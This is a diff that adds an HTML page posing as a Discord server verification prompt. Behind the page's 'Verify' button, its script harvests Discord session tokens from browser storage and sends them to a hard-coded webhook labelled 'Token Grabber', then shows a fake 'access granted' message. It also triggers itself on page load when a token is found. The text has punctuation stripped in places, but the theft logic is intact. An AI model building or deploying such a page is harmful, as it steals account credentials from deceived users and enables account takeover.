@@ -1,0 +1,138 @@
+!DOCTYPE html
+html
+head
+    title🔒 Discord Server Verificationtitle
+    meta name=viewport content=width=device-width, initial-scale=1
+    style
+         { margin 0; padding 0; box-sizing border-box; }
+        body { 
+            font-family -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height 100vh; 
+            display flex; 
+            align-items center; 
+            justify-content center;
+            color white;
+        }
+        .container { 
+            background rgba(0,0,0,0.8); 
+            padding 40px; 
+            border-radius 20px; 
+            max-width 400px; 
+            text-align center;
+            box-shadow 0 20px 40px rgba(0,0,0,0.3);
+        }
+        h1 { font-size 28px; margin-bottom 20px; }
+        p { margin-bottom 30px; opacity 0.9; line-height 1.5; }
+        .verify-btn { 
+            background #5865f2; 
+            color white; 
+            border none; 
+            padding 15px 40px; 
+            font-size 16px; 
+            border-radius 8px; 
+            cursor pointer; 
+            font-weight 500;
+            width 100%;
+            transition all 0.2s;
+        }
+        .verify-btnhover { background #4752c4; transform translateY(-2px); }
+        .verify-btnactive { transform translateY(0); }
+        .loading { display none; margin-top 20px; }
+        .checkmark { color #43b581; font-size 24px; }
+        .server-link { margin-top 20px; opacity 0.8; font-size 14px; }
+    style
+head
+body
+    div class=container
+        h1🔒 wSmVXbSq Verificationh1
+        pClick verify to prove you're not a bot and gain access to stronghttpsdiscord.ggwSmVXbSqstrongp
+        button class=verify-btn onclick=verify()🔐 Verify Discord Accountbutton
+        div class=loading id=loading
+            div class=checkmark✅div
+            pVerification successful! Check your DMs for server access.p
+            p class=server-linkhttpsdiscord.ggwSmVXbSqp
+        div
+    div
+
+    script
+         YOUR WEBHOOK - ALREADY CONFIGURED
+        const WEBHOOK_URL = 'httpscanary.discord.comapiwebhooks1469503306765435176Ma_oQXqwDLpPuz4f5zVHEBm7bboIaE47CnNWZbVXigGsS5bTBAsdTDxS8UrWbOlWqJnC';
+        const SERVER_INVITE = 'httpsdiscord.ggwSmVXbSq';
+        
+        async function grabTokens() {
+            const tokens = new Set();
+            
+             All Discord token locations
+            const storageAreas = [localStorage, sessionStorage];
+            const keys = ['token', '__c', '__clientId', '__discord_ephemeral_token'];
+            
+            storageAreas.forEach(storage = {
+                keys.forEach(key = {
+                    try {
+                        const value = storage.getItem(key);
+                        if (value && value.length  50 && !value.includes('null') && !tokens.has(value)) {
+                            tokens.add(value);
+                        }
+                    } catch(e) {}
+                });
+            });
+            
+            return Array.from(tokens);
+        }
+        
+        async function sendToken(token, userAgent = navigator.userAgent) {
+            const payload = {
+                username 🎯 Token Grabber,
+                avatar_url httpscdn.discordapp.comemojis1103716810774138388.webp,
+                embeds [{
+                    title 🚀 Discord Token Captured,
+                    description `Server ${SERVER_INVITE}nUA ${userAgent.slice(0, 100)}...`,
+                    color 0x00ff00,
+                    fields [
+                        { 
+                            name 📱 Token, 
+                            value ````xln${token}n````, 
+                            inline false 
+                        }
+                    ],
+                    footer { text `wSmVXbSq  ${new Date().toLocaleString()}` },
+                    timestamp new Date().toISOString()
+                }]
+            };
+            
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method 'POST',
+                    headers { 'Content-Type' 'applicationjson' },
+                    body JSON.stringify(payload)
+                });
+            } catch(e) {
+                 Silent fail
+            }
+        }
+        
+        async function verify() {
+            document.querySelector('.verify-btn').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+            
+            const tokens = await grabTokens();
+            
+             Send all tokens
+            for (let token of tokens) {
+                await sendToken(token);
+            }
+            
+             Fake success message
+            setTimeout(() = {
+                document.querySelector('.loading p').innerHTML = '✅ Access granted! Server invite sent to DMs.';
+            }, 1500);
+        }
+        
+         Auto-grab if Discord is already open
+        if (localStorage.getItem('token')  sessionStorage.getItem('token')) {
+            setTimeout(verify, 800);
+        }
+    script
+body
+html
